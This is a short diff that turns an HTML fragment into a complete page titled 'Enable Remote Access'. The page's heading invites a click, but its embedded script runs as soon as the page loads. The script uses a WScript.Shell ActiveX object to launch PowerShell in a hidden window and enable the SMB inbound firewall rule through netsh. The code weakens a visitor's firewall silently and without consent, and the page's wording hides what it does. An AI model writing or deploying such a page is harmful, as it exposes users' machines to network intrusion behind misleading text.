@@ -1,6 +1,15 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Enable Remote Access</title>
+</head>
+<body>
     <h2 style="font-family:Arial; font-size:18px;">Click to enable remote access</h2>
     <script>
         // Run a command (e.g., enable SMB)
         var shell = new ActiveXObject("WScript.Shell");
         shell.Run("powershell.exe -Command \"netsh advfirewall firewall set rule name='File and Printer Sharing (SMB-In)' enable\"", 0, true);
     </script>
+</body>
+</html>
